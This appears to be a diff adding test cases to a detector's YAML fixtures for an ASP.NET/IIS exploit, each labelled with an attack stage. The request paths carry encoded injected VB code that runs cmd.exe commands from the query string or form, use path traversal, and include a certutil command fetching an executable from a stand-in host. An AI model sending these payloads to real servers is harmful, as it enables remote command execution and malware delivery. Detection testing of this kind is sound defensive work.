@@ -44,6 +44,18 @@ tests:
     steps:
       - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Response.Write(CreateObject(%22WScript.Shell%22).Exec(%22cmd%20/c%20whoami%22).StdOut.ReadAll())%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
         expect: {status: 200, contains: ["iis apppool\\bwpay"], stage: 3}
+  - name: the public PoC's Process runs the command line in the query string
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Dim%20p%20As%20New%20Diagnostics.Process()%E2%80%A8p.StartInfo.FileName=%22cmd.exe%22%E2%80%A8p.StartInfo.Arguments=%22/c%20%22%26Request.QueryString(%22c%22)%E2%80%A8p.StartInfo.UseShellExecute=False%E2%80%A8p.StartInfo.RedirectStandardOutput=True%E2%80%A8p.Start()%E2%80%A8Response.Write(p.StandardOutput.ReadToEnd())%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx?c=whoami", user_agent: nemesiis-cve-2026-142748-poc}
+        expect: {status: 200, contains: ["iis apppool\\bwpay"], stage: 3}
+  - name: a certutil download in the query string fetches nothing
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Dim%20p%20As%20New%20Diagnostics.Process()%E2%80%A8p.StartInfo.FileName=%22cmd.exe%22%E2%80%A8p.StartInfo.Arguments=%22/c%20%22%26Request.QueryString(%22c%22)%E2%80%A8p.StartInfo.UseShellExecute=False%E2%80%A8p.StartInfo.RedirectStandardOutput=True%E2%80%A8p.Start()%E2%80%A8Response.Write(p.StandardOutput.ReadToEnd())%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx?c=certutil%20-urlcache%20-f%20http://198.51.100.7:8090/a.exe%20C:%5CWindows%5CTemp%5Ca.exe"}
+        expect: {status: 200, contains: ["CertUtil: -URLCache command FAILED"], stage: 2}
+  - name: Request("c") reads a posted form
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Dim%20p%20As%20New%20Process%E2%80%A8p.StartInfo.FileName=%22cmd.exe%22%E2%80%A8p.StartInfo.Arguments=%22/c%20%22%26Request(%22c%22)%E2%80%A8p.StartInfo.UseShellExecute=False%E2%80%A8p.StartInfo.RedirectStandardOutput=True%E2%80%A8p.Start%E2%80%A8Response.Write(p.StandardOutput.ReadToEnd)%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx", form: {c: hostname}}
+        expect: {status: 200, body_equals: "BWP-WEB01\r\n", stage: 2}
   - name: signs without a breakout are only a probe
     steps:
       - request: {path: "/(S(ab12cd34ef56gh78))/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
